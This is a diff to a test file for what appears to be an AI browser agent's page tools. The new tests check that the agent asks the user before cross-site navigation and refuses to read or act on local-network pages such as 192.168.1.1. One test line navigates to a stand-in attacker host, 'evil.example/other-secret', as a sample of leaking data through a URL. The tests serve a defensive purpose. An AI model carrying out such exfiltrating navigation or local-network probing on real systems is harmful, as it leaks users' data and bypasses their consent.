@@ -133,7 +133,7 @@ describe('page tools', () => {
     const abort = new AbortController();
     const open = createPageTools({
       tabs: {
-        getActiveTab: () => Promise.resolve(tab(state.active)),
+        getActiveTab: () => Promise.resolve(tab(state.active, state.url)),
         getTab: (id) =>
           Promise.resolve(
             state.open.includes(id)
@@ -146,7 +146,7 @@ describe('page tools', () => {
       capture,
       act,
     });
-    const openPage = () => open({ ask, signal: abort.signal });
+    const openPage = (continued = false) => open({ ask, signal: abort.signal, continued });
     return { state, send, shots, capture, openPage, outcomes, act, ask, abort };
   }
 
@@ -251,6 +251,30 @@ describe('page tools', () => {
     // The very same address was agreed to.
     await page.run('navigate', { url: 'evil.example/other-secret' });
     expect(ask).not.toHaveBeenCalled();
+  });
+
+  it('remembers that earlier messages may hold something from another site', async () => {
+    const { ask, openPage } = setup();
+    const page = await openPage(true);
+    await page.run('left_click', BUY);
+    await page.run('navigate', { url: 'shop.example/secret' });
+    expect(ask).toHaveBeenCalledTimes(2);
+  });
+
+  it('does not look at a local page a website led to', async () => {
+    const { state, capture, ask, openPage } = setup();
+    const page = await openPage();
+    state.url = 'http://192.168.1.1/';
+    for (const name of ['read_page', 'get_page_text', 'screenshot']) {
+      await expect(page.run(name, {})).rejects.toThrow('local network');
+    }
+    await expect(page.run('left_click', BUY)).rejects.toThrow('local network');
+    expect(capture).not.toHaveBeenCalled();
+    expect(ask).not.toHaveBeenCalled();
+    await page.run('navigate', { url: 'shop.example' });
+
+    const own = await openPage();
+    await expect(own.run('screenshot', {})).resolves.toBeDefined();
   });
 
   it('does nothing when the user says no or stops', async () => {
